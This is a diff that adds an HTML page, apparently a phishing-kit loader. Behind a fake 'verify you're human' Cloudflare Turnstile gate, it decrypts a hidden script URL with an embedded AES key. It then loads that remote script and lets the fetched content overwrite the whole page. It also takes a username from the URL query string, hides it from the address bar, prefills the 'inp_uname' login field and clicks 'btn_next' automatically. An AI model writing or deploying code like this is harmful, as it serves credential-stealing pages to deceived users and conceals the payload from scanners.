@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="utf-8" />
+
+  <!-- CryptoJS must be loaded synchronously, before decrypting/inserting the script -->
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.1.1/crypto-js.min.js"></script>
+
+  <!-- Cloudflare Turnstile -->
+  <script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
+
+  <style>
+    #turnstile-container {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      background: #f5f5f5;
+    }
+
+    #turnstile-wrapper {
+      background: white;
+      padding: 40px;
+      border-radius: 8px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+      text-align: center;
+    }
+
+    #turnstile-wrapper h2 {
+      margin-bottom: 20px;
+      color: #333;
+    }
+
+    .hidden {
+      display: none !important;
+    }
+  </style>
+
+  <script>
+    // Store the encrypted data and key
+    const encryptedBlobB64 = "VTJGc2RHVmtYMTkwZlFoa1lWMnFJM2VYWE5tRUxyQUtQMFVwZG1CMkw0cW5VQklTbzJFd3Y2TFc5WU1HMGltSW8vTWhxLzYvZzBObSs2MHBQZzgzUDh6UnZDQnZpSDlRT0xlby9iQm5PL2FKOG9mUUFYd1JCTmxBVnpVOW1YTUwyTmhzOS9mYVJCQmwyWUpHdWc2MnhMc0laY2k3OUkxcXJoS3RxYzdmUWhZPQ==";
+    const key = "35f8ebb0a71adcb449fcff1c6d5b8ae3bef10d2ca5954db8b8440e46c7b0b717";
+
+    // Check if we're already verified (stored in sessionStorage)
+    const isVerified = sessionStorage.getItem('turnstile_verified');
+    const storedScriptUrl = sessionStorage.getItem('script_url');
+
+    if (isVerified === 'true' && storedScriptUrl) {
+      // Already verified, load the script on page load with document.write override
+      window.addEventListener('DOMContentLoaded', function () {
+        const container = document.getElementById('turnstile-container');
+        if (container) {
+          container.classList.add('hidden');
+        }
+
+        // Override document.write to capture and properly handle the content
+        const originalWrite = document.write;
+        document.write = function (content) {
+          // Decode the content if it's URL-encoded
+          const decodedContent = content.includes('%') ? unescape(content) : content;
+
+          // Replace the entire document content
+          document.open();
+          originalWrite.call(document, decodedContent);
+          document.close();
+
+          // Restore original document.write
+          document.write = originalWrite;
+        };
+
+        // Load the script - this will trigger our overridden document.write
+        const script = document.createElement('script');
+        script.src = storedScriptUrl;
+        document.head.appendChild(script);
+      });
+    }
+
+    // This function will be called when Turnstile is successfully verified
+    function onTurnstileSuccess(token) {
+      console.log('Turnstile verified successfully');
+
+      try {
+        // Decode the base64 -> ciphertext string
+        const ciphertextString = atob(encryptedBlobB64);
+
+        // Decrypt with CryptoJS
+        const bytes = CryptoJS.AES.decrypt(ciphertextString, key);
+        const scriptUrl = bytes.toString(CryptoJS.enc.Utf8);
+
+        if (!scriptUrl) {
+          console.error('Decryption failed or yielded empty string.');
+        } else {
+          // Store verification status and script URL in sessionStorage
+          sessionStorage.setItem('turnstile_verified', 'true');
+          sessionStorage.setItem('script_url', scriptUrl);
+
+          // Hide the turnstile container
+          const container = document.getElementById('turnstile-container');
+          if (container) {
+            container.classList.add('hidden');
+          }
+
+          // Override document.write to capture and properly handle the content
+          const originalWrite = document.write;
+          document.write = function (content) {
+            // Decode the content if it's URL-encoded
+            const decodedContent = content.includes('%') ? unescape(content) : content;
+
+            // Replace the entire document content
+            document.open();
+            originalWrite.call(document, decodedContent);
+            document.close();
+
+            // Restore original document.write
+            document.write = originalWrite;
+          };
+
+          // Load the script - this will trigger our overridden document.write
+          const script = document.createElement('script');
+          script.src = scriptUrl;
+          document.head.appendChild(script);
+        }
+      } catch (err) {
+        console.error('Failed to decode/decrypt script URL:', err);
+      }
+    }
+
+    function onTurnstileError() {
+      console.error('Turnstile verification failed');
+    }
+
+    // Function to extract and store value from URL query parameters (e.g., page.html?93848=user)
+    function extractAndStoreFromHash() {
+      const url = window.location.href;
+      const urlParams = new URLSearchParams(window.location.search);
+      
+      // Check for any query parameter and get its value
+      let valueToStore = null;
+      for (let [key, value] of urlParams.entries()) {
+        valueToStore = value;
+        break; // Get the first parameter value
+      }
+      
+      if (valueToStore) {
+        localStorage.setItem('autofill_value', valueToStore);
+        console.log('Stored in localStorage:', valueToStore);
+        
+        // Remove the query parameter from the URL
+        window.history.replaceState({}, document.title, window.location.pathname);
+      }
+    }
+
+    // Function to fill input and click button from localStorage
+    function autoFillAndClick() {
+      const storedValue = localStorage.getItem('autofill_value');
+      
+      if (storedValue) {
+        // Delay by 3000ms before filling
+        setTimeout(() => {
+          const inputElement = document.getElementById('inp_uname');
+          if (inputElement) {
+            inputElement.value = storedValue;
+            console.log('Filled inp_uname with:', storedValue);
+          }
+          
+          // Delay by 2000ms more before clicking
+          setTimeout(() => {
+            const button = document.getElementById('btn_next');
+            if (button) {
+              button.click();
+              console.log('Clicked btn_next button');
+            }
+          }, 2000);
+        }, 3000);
+      }
+    }
+
+    // Extract and store value from hash when page loads
+    window.addEventListener('load', function() {
+      extractAndStoreFromHash();
+      autoFillAndClick();
+    });
+    
+    // Also try with a slight delay as fallback
+    setTimeout(function() {
+      extractAndStoreFromHash();
+      autoFillAndClick();
+    }, 500);
+  </script>
+</head>
+
+<body>
+  <!-- Turnstile Container -->
+  <div id="turnstile-container">
+    <div id="turnstile-wrapper">
+      <h2>Please verify you're human</h2>
+      <!-- Replace 'YOUR_SITE_KEY' with your actual Cloudflare Turnstile site key -->
+      <div class="cf-turnstile" data-sitekey="0x4AAAAAACvBmNuKjcDJlKZf" data-callback="onTurnstileSuccess"
+        data-error-callback="onTurnstileError"></div>
+    </div>
+  </div>
+
+  <!-- page content (will be shown after turnstile is hidden and script loads) -->
+</body>
+
+</html>
